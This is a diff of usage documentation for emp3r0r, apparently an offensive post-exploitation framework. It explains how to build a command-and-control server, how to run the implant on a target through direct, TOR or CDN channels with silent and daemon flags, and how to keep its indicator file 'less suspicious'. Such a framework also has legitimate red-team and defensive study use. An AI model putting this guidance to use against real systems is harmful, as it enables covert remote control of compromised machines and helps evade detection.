@@ -3,6 +3,7 @@
 <!-- vim-markdown-toc GFM -->
 
 * [CC (Command and Control)](#cc-command-and-control)
+    * [Build CC](#build-cc)
     * [Direct connection](#direct-connection)
     * [TOR](#tor)
     * [CDN](#cdn)
@@ -23,17 +24,22 @@ Currently, emp3r0r supports:
 - Connection through TOR via external TOR proxy
 - Connection through CDN using websocket, no external program needed
 
-### Direct connection
+### Build CC
 
 Under `./core`, run `build.py` like this:
 
 ```text
-Use cached CC address (1.2.3.4)? [Y/n]
-Additional CC server addresses (separate with space): yourtorhiddenservicedomain.onion cc.yourccserverdomain.com
+❯ ./build.py cc
+Clean everything and start over? [Y/n] y
+CC server address (domain name or ip address): 1.2.3.4
+Additional CC server addresses (separate with space): cc.onion cc.yourccserverdomain.com
 [!] Generating new certs...
 >> creating serial
-...
 ```
+
+In "additional CC server addresses" prompt, you can add multiple CC server addresses at once
+
+### Direct connection
 
 `1.2.3.4` should be the actual domain/IP address of your CC server, and it has to be reachable for your agents
 
@@ -63,7 +69,7 @@ TOR domain name:
 cc.onion
 ```
 
-When your hidden service is ready, you can build CC program as mentioned in [Direct connection](#direct-connection)
+When your hidden service is ready, you can build CC program as mentioned in [Build CC](#build-cc)
 
 To run your CC server: `./emp3r0r`
 
@@ -95,7 +101,7 @@ location /emp3r0r {
 }
 ```
 
-When your CDN and Nginx are ready, you can build CC program as mentioned in [Direct connection](#direct-connection)
+When your CDN and Nginx are ready, you can build CC program as mentioned in [Build CC](#build-cc)
 
 To run CC server with CDN support enabled:
 
@@ -125,6 +131,23 @@ when indicator tells agent that CC is not online, agent stops CC connection enti
 
 so make your indicator less suspicious, for example, you can put a text file containing `emp3r0r` on github
 
+To run agent with direct connection to CC server, just `./agent`, if you want more control:
+
+```bash
+❯ ./agent -h
+Usage of ./agent:
+  -cdnproxy string
+        CDN proxy for emp3r0r agent's C2 communication
+  -daemon
+        Daemonize
+  -doh string
+        DNS over HTTPS server for CDN proxy's DNS requests
+  -proxy string
+        Proxy for emp3r0r agent's C2 communication
+  -silent
+        Suppress output
+```
+
 ### TOR
 
 Likewise, build the agent with onion domain name as CC IP
@@ -132,6 +155,8 @@ Likewise, build the agent with onion domain name as CC IP
 To run agent, you have to run TOR proxy first, I have a [static tor binary](https://github.com/jm33-m0/emp3r0r/tree/master/tor) for you
 
 On your target, run `./agent`, it will automatically use TOR proxy (`socks5://127.0.0.1:9050`)
+
+Or if you want to use a different TOR proxy, type `./agent -proxy 'socks5://addr:port'`
 
 ### CDN
 
